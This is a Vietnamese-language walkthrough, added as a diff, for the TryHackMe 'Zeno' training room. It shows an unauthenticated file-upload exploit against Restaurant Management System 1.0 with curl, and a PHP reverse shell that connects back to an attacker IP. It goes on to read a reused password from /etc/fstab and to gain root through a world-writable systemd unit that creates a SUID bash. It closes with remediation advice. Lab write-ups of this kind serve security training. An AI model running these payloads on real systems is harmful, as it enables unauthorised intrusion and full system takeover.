@@ -1,0 +1,159 @@
+---
+title: 'Zeno'
+description: 'RCE qua file-upload không cần auth trên Restaurant Management System cho apache; một password CIFS cleartext trong /etc/fstab được dùng lại cho một user; và một unit systemd chạy root nhưng world-writable cộng sudo reboot cho ra root.'
+date: 2026-04-01
+platform: tryhackme
+room: 'Zeno'
+roomUrl: 'https://tryhackme.com/room/zeno'
+difficulty: medium
+tags:
+  - 'web'
+  - 'file-upload'
+  - 'rce'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'unrestricted file upload'
+  - 'world-readable secret file'
+  - 'password reuse'
+  - 'weak service executable permissions'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Zeno — RMS file-upload RCE không cần auth, một password trong fstab, và unit systemd ghi được để lên root**
+
+_Một walkthrough cho phòng "Zeno" của TryHackMe: một Restaurant Management System trên một cổng cao gục trước một arbitrary file-upload RCE không cần xác thực, một mật khẩu cleartext bỏ lại trong_ _`/etc/fstab`_ _bị dùng lại cho một user local, và một unit systemd chạy root nhưng world-writable — được trigger qua một lệnh reboot được sudo — thả ra một SUID shell._
+
+> Zeno là máy huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên một mục tiêu luyện tập hợp pháp. Mật khẩu thu được và flag được che — các giá trị `<redacted>` hoặc `THM{<redacted>}` là thật trên máy nhưng được giữ kín ở đây.
+
+---
+
+### **TL;DR — toàn bộ chuỗi**
+
+<Callout type="tldr">
+
+Cổng 12340 phục vụ một **Restaurant Management System 1.0** dưới `/rms` → `admin/foods-exec.php` của nó nhận một file PHP **không cần xác thực** (EDB-47520); upload một reverse shell, truy cập nó dưới `/rms/images/`, và lấy shell dưới **apache** → `/etc/fstab` chứa một **password CIFS cleartext** được user **edward** dùng lại (user flag) → `/etc/systemd/system/zeno-monitoring.service` **world-writable** và chạy `User=root`, và edward có `sudo reboot` (NOPASSWD) → viết lại `ExecStart` của unit để tạo một **SUID bash**, reboot để trigger → `./bash -p` → **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+```text
+22/tcp     OpenSSH 7.4
+12340/tcp  Apache 2.4.6 (CentOS) PHP/5.4.16
+```
+
+`gobuster` trên cổng 12340 tìm ra `/rms` — một **Restaurant Management System 1.0** của SourceCodester.
+
+### **Điểm yếu: một upload không bao giờ kiểm tra bạn là ai**
+
+RMS 1.0 có một RCE công khai (Idad Shah, EDB-47520). Script gốc hardcode một admin session cookie, khiến nó trông như cần xác thực — nhưng endpoint upload không hề kiểm tra session, nên toàn bộ hoạt động ẩn danh.
+
+<Callout type="insight">
+
+Handler "add food" của admin `/rms/admin/foods-exec.php` nhận một file `photo` và thả nó thẳng vào thư mục được web phục vụ `/rms/images/` **không kiểm tra auth và không lọc type/đuôi**. Upload một file `.php` là bạn có thực thi mã từ xa trước cả khi đăng nhập. Cookie hardcode trong exploit công khai chỉ là đòn giả — bỏ nó đi request vẫn thành công.
+
+</Callout>
+
+### **Bước 1 — file upload không cần auth → shell dưới apache**
+
+Một exploit tối giản POST một PHP reverse shell làm trường `photo`, rồi request nó:
+
+```text
+# POST the payload (no auth), then trigger it
+curl -s -F 'photo=@exploit.php;type=text/html' -F 'submit=Add' \
+     "http://$IP:12340/rms/admin/foods-exec.php"
+curl -s "http://$IP:12340/rms/images/exploit.php"   # fires the reverse shell
+```
+
+Trong đó `exploit.php` là một PHP connect-back kinh điển:
+
+```text
+<?php $sock=fsockopen("<attacker-ip>",4444); $proc=proc_open("/bin/sh -i", array(0=>$sock,1=>$sock,2=>$sock), $pipes); ?>
+```
+
+Bắt nó và nâng cấp:
+
+```text
+nc -lvnp 4444
+# uid=48(apache) ... context=system_u:system_r:httpd_t:s0
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+```
+
+### **Bước 2 — một password trong fstab, dùng lại cho edward (user flag)**
+
+`/etc/passwd` cho thấy một user không phải hệ thống **edward**. `config.php` của app có creds DB cleartext, nhưng chúng không dùng được cho edward hay root. Rò rỉ thật nằm trong `/etc/fstab` — một CIFS mount bị comment với credential nhút trong dòng:
+
+```text
+cat /etc/fstab
+# //10.x.x.x/secret-share /mnt/secret-share cifs ...,username=zeno,password=<redacted>,domain=localdomain,...
+```
+
+Password đó được edward dùng lại:
+
+```text
+su edward        # password from fstab
+[edward@zeno ~]$ cat user.txt
+# THM{<redacted>}
+```
+
+### **Bước 3 — root qua unit systemd ghi được + sudo reboot**
+
+Hai phát hiện kết hợp thành root:
+
+```text
+sudo -l
+# (ALL) NOPASSWD: /usr/sbin/reboot
+
+ls -l /etc/systemd/system/zeno-monitoring.service
+# -rw-rw-rw- 1 root root ...   <- world-writable
+cat /etc/systemd/system/zeno-monitoring.service
+# [Service] User=root  ExecStart=/root/zeno-monitoring.py
+```
+
+Edward không restart được service, nhưng không cần — anh ta có thể reboot máy, và unit chạy bằng root khi boot. Viết lại `ExecStart` để tạo một SUID bash, rồi trigger nó:
+
+```text
+vim /etc/systemd/system/zeno-monitoring.service
+# ExecStart=/bin/bash -c 'cp /bin/bash /mnt/bash; chmod u+s /mnt/bash'
+
+sudo /usr/sbin/reboot
+# reconnect over SSH once it is back
+/mnt/bash -p
+bash-4.2# id; cat /root/root.txt
+# uid=0(root) ... ; THM{<redacted>}
+```
+
+### **Mức độ ảnh hưởng**
+
+<Callout type="critical">
+
+**Nghiêm trọng — RCE không cần xác thực dẫn tới root.** Upload của RMS là thực thi mã từ xa, trước xác thực (\~**CVSS 3.1 9.8**, `AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Unit root ghi được sau đó là một local root sạch sẽ: một user không đặc quyền sửa thứ mà root sẽ thực thi, và một lệnh reboot được phép kéo cò. Creds cleartext trong `/etc/fstab` bắc cầu giữa hai nửa.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Siết upload của RMS** (hoặc bỏ RMS 1.0): bắt buộc xác thực, validate type file, và lưu upload ngoài web root trong một thư mục không thực thi được.
+2. **Không bao giờ đặt credential trong** **`/etc/fstab`** (nó world-readable). Dùng một file `credentials=` chỉ root (mode 600) cho CIFS mount, và đừng dùng lại password đó cho tài khoản đăng nhập.
+3. **Sửa quyền file unit.** File trong `/etc/systemd/system` phải là `root:root`, mode `644`; một unit world-writable chạy bằng root là privesc tức thì.
+4. **Giới hạn quyền sudo.** `NOPASSWD: reboot` chỉ vô hại khi không có thứ gì root-thực-thi mà user ghi được — ở đây nó chính là cái cò.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Exploit "authenticated" đáng xem lại lần hai.** Một cookie hardcode không chứng minh endpoint kiểm tra nó — bỏ đi và thử.
+- **`/etc/fstab`** **là một file credential.** Các mount CIFS/NFS thường làm lộ password dạng cleartext; luôn đọc nó, và thử dùng lại trên mọi tài khoản local.
+- **Một unit ghi được + một cách khiến root chạy lại nó = root.** Bạn không cần quyền restart nếu có thể reboot, đăng xuất/nhập lại, hoặc chờ một timer.
+- **Enumerate quyền, không chỉ binary.** Phát hiện quyết định là một mode file (`-rw-rw-rw-`), không phải một chương trình.
+
+Cảm ơn bạn đã đọc. Zeno là một box hai tầng gọn gàng: một upload không cần auth cho foothold, và một root service world-writable — cộng một lệnh reboot bạn được phép chạy — cho phần kết.
